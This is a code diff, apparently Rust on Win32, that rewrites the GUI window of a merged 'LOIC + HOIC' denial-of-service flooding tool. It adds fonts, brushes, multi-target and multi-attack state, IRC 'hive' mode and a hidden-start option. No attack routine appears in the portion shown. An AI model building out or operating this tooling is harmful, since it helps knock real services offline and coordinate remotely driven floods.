     let group_class = w::wide("LOIC_GROUPBOX");
     let label_class = w::wide("LOIC_LABEL");
 
     let bg_brush = unsafe { w::CreateSolidBrush(w::rgb(12, 24, 32)) };
     let edit_brush = unsafe { w::CreateSolidBrush(w::rgb(24, 48, 64)) };
+    let list_brush = unsafe { w::CreateSolidBrush(w::rgb(6, 14, 20)) };
     let btn_brush = unsafe { w::CreateSolidBrush(w::rgb(32, 64, 96)) };
     let azure_brush = unsafe { w::CreateSolidBrush(w::rgb(240, 255, 255)) };
     let blue_brush = unsafe { w::CreateSolidBrush(w::rgb(86, 150, 192)) };
@@ -2102,16 +2561,19 @@ pub fn create(
     let btn_shadow_brush = unsafe { w::CreateSolidBrush(w::rgb(11, 21, 32)) };
     let black_brush = unsafe { w::CreateSolidBrush(w::rgb(0, 0, 0)) };
 
-    let arial = w::wide("Arial");
-    let make_font = |height: i32, weight: i32, italic: u32| unsafe {
+    let ui_font = w::wide("Segoe UI");
+    let mono_font = w::wide("Consolas");
+    let make_font = |face: &[u16], height: i32, weight: i32, italic: u32| unsafe {
         w::CreateFontW(
             height, 0, 0, 0, weight, italic, 0, 0, w::DEFAULT_CHARSET, 0, 0,
-            w::DEFAULT_QUALITY, w::FF_DONTCARE, arial.as_ptr(),
+            w::CLEARTYPE_QUALITY, w::FF_DONTCARE, face.as_ptr(),
         )
     };
-    let font_label = make_font(-11, w::FW_NORMAL, 0);
-    let font_attack = make_font(-16, w::FW_NORMAL, 0);
-    let font_target = make_font(-60, w::FW_BOLD, 1);
+    let font_label = make_font(&ui_font, -12, w::FW_NORMAL, 0);
+    let font_attack = make_font(&ui_font, -17, w::FW_NORMAL, 0);
+    let font_list = make_font(&mono_font, -12, w::FW_NORMAL, 0);
+    let font_output = make_font(&ui_font, -24, w::FW_BOLD, 0);
+    let font_status = make_font(&ui_font, -15, w::FW_BOLD, 0);
 
     let big_icon = load_icon(0);
     let small_icon = load_icon(3);
@@ -2169,16 +2631,14 @@ pub fn create(
 
     let konami_unlocked = konami_path().exists();
     let title_text = if konami_unlocked {
-        "Low Orbit Ion Cannon | When harpoons, air strikes and nukes fail | v. 2.9.9.99 | *UNLEASHED*"
+        "LOIC + HOIC Unified | Low & High Orbit Ion Cannon | v. 2.1.0 | *UNLEASHED*"
     } else {
-        "Low Orbit Ion Cannon | When harpoons, air strikes and nukes fail | v. 2.9.9.99"
+        "LOIC + HOIC Unified | Low & High Orbit Ion Cannon | v. 2.1.0"
     };
     let title = w::wide(title_text);
     let style = (w::WS_OVERLAPPEDWINDOW & !w::WS_MAXIMIZEBOX) | w::WS_CLIPCHILDREN;
-    let menu = unsafe { crate::shell::build_menu() };
-    let mut rc = w::RECT { left: 0, top: 0, right: 983, bottom: 486 };
-    // bMenu = 1 reserves the unified Mode menu bar above the unchanged client area.
-    unsafe { w::AdjustWindowRectEx(&mut rc, style, 1, 0) };
+    let mut rc = w::RECT { left: 0, top: 0, right: CLIENT_W, bottom: CLIENT_H };
+    unsafe { w::AdjustWindowRectEx(&mut rc, style, 0, 0) };
     let ww = rc.right - rc.left;
     let wh = rc.bottom - rc.top;
     let screen_w = unsafe { w::GetSystemMetrics(w::SM_CXSCREEN) };
@@ -2194,19 +2654,29 @@ pub fn create(
             ww,
             wh,
             0,
-            menu,
+            0,
             inst,
             std::ptr::null_mut(),
         )
     };
     if hwnd == 0 {
-        return None;
+        unsafe {
+            for h in [
+                bg_brush, edit_brush, list_brush, btn_brush, azure_brush, blue_brush,
+                shadow_brush, highlight_brush, btn_shadow_brush, black_brush,
+                font_label, font_attack, font_list, font_output, font_status,
+            ] {
+                w::DeleteObject(h);
+            }
+        }
+        return;
     }
     let mut app = Box::new(App {
         hwnd,
         controls: HashMap::new(),
         bg_brush,
         edit_brush,
+        list_brush,
         btn_brush,
         azure_brush,
         blue_brush,
@@ -2216,12 +2686,16 @@ pub fn create(
         black_brush,
         font_label,
         font_attack,
-        font_target,
-        target_ip: String::new(),
-        target_host: String::new(),
+        font_list,
+        font_output,
+        font_status,
         konami_unlocked,
         konami_pos: 0,
-        attack: None,
+        targets: Vec::new(),
+        firing: false,
+        attacks: Vec::new(),
+        hoic_attack: None,
+        hoic_total: Arc::new(AtomicU64::new(0)),
         irc: None,
         overlord: OverlordRuntime {
             enabled: false,
@@ -2247,10 +2721,21 @@ pub fn create(
         set_radio(&app, ID_HIVE_ON);
         start_hive(&mut app);
     }
-    let speed_label = ctrl(&app, ID_SPEED_LABEL);
+    let window = MainWindow { hwnd, app };
+    let speed_label = ctrl(&window.app, ID_SPEED_LABEL);
     unsafe {
+        w::ShowWindow(hwnd, if hidden { w::SW_MINIMIZE } else { w::SW_SHOW });
+        w::InvalidateRect(hwnd, std::ptr::null(), 1);
+        w::UpdateWindow(hwnd);
         w::InvalidateRect(speed_label, std::ptr::null(), 1);
         w::SetTimer(hwnd, ID_TIMER, 20, std::ptr::null_mut());
     }
-    Some(LoicWindow { hwnd, app })
+    let mut msg: w::MSG = unsafe { std::mem::zeroed() };
+    while unsafe { w::GetMessageW(&mut msg, 0, 0, 0) } > 0 {
+        unsafe {
+            w::TranslateMessage(&msg);
+            w::DispatchMessageW(&msg);
+        }
+    }
+    drop(window);
 }
